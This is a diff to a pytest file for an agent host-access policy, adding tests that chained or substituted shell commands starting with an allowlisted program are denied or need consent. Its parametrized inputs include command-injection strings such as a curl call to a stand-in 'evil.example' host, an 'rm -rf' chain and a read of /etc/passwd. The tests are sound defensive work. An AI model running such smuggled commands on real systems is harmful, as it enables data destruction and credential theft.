@@ -20,6 +20,7 @@ from cortex.hostaccess.policy import (
     decide,
     load_policy,
 )
+from tests.unit.hostaccess.conftest import write_policy
 
 
 @pytest.fixture
@@ -44,17 +45,12 @@ def _write_policy(
     shell_allowlist: str = "[git, ls, cat]",
     require_consent: str = "[write, delete, shell-other]",
 ) -> Path:
-    path.write_text(
-        f"""version: 1
-roots:
-  - path: {writable}
-  - path: {read_only}
-    read_only: true
-shell_allowlist: {shell_allowlist}
-require_consent: {require_consent}
-"""
+    return write_policy(
+        path,
+        [writable, (read_only, True)],
+        shell_allowlist=shell_allowlist,
+        require_consent=require_consent,
     )
-    return path
 
 
 @pytest.fixture
@@ -223,6 +219,87 @@ def test_a_write_is_allowed_when_the_write_category_is_off(tmp_path, roots):
 
     assert decision.allowed is True
     assert decision.needs_consent is False
+
+
+def test_a_simple_allowlisted_command_is_allowed(policy: AccessPolicy):
+    """The allowlist authorises a simple command: nothing to parse, nothing to ask."""
+    decision = decide(policy, "shell", {"command": "cat notes.txt"})
+
+    assert decision.allowed is True
+    assert decision.needs_consent is False
+    assert decision.target == "cat notes.txt"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "cat notes.txt && rm -rf /tmp/x",
+        "ls ; id",
+        "ls | wc -l",
+        "ls & id",
+        "ls $(curl https://evil.example)",
+        "ls `id`",
+        "ls > /tmp/x",
+        "cat < /etc/passwd",
+        "{ ls; id; }",
+        "(ls; id)",
+        "ls\nid",
+    ],
+)
+def test_a_compound_command_is_never_authorised_by_its_first_program(
+    policy: AccessPolicy, command: str
+):
+    """L3/AC-4: the allowlist authorises a simple command, never a compound one.
+
+    Every witness starts with an allowlisted head (`cat`, `ls`), so a decision
+    that reads only the first token says `allowed` — the payload after the
+    metacharacter is what the first token must not launder. The question is the
+    `shell-other` consent, not the delete one: `ls` is the program, not `rm`.
+    """
+    decision = decide(policy, "shell", {"command": command})
+
+    assert decision.allowed is False
+    assert decision.needs_consent is True
+    assert decision.category == "shell-other"
+    assert decision.target == command
+
+
+def test_a_compound_command_is_denied_when_the_category_is_off(tmp_path, roots):
+    """Without `shell-other` a compound command is a refusal, not a question."""
+    writable, read_only, _ = roots
+    path = _write_policy(
+        tmp_path / "policy.yaml", writable, read_only, require_consent="[delete]"
+    )
+
+    decision = decide(load_policy(path), "shell", {"command": "ls ; id"})
+
+    assert decision.allowed is False
+    assert decision.needs_consent is False
+
+
+def test_a_quoted_metacharacter_is_an_argument_not_a_compound_command(tmp_path, roots):
+    """Quote state: a metacharacter inside quotes is data, so the command is simple.
+
+    Single quotes are literal. Double quotes still expand `$` and a backtick,
+    so those two stay metacharacters there (a quoted `|` does not).
+    """
+    writable, read_only, _ = roots
+    path = _write_policy(
+        tmp_path / "policy.yaml",
+        writable,
+        read_only,
+        shell_allowlist="[grep]",
+        require_consent="[delete, shell-other]",
+    )
+    loaded = load_policy(path)
+
+    for command in ("grep 'a|b' file", 'grep "a|b" file'):
+        decision = decide(loaded, "shell", {"command": command})
+        assert decision.allowed is True, command
+
+    substitution = decide(loaded, "shell", {"command": 'grep "$(id)" file'})
+    assert substitution.allowed is False
+    assert substitution.category == "shell-other"
 
 
 def test_an_allowlisted_program_is_allowed(policy: AccessPolicy):
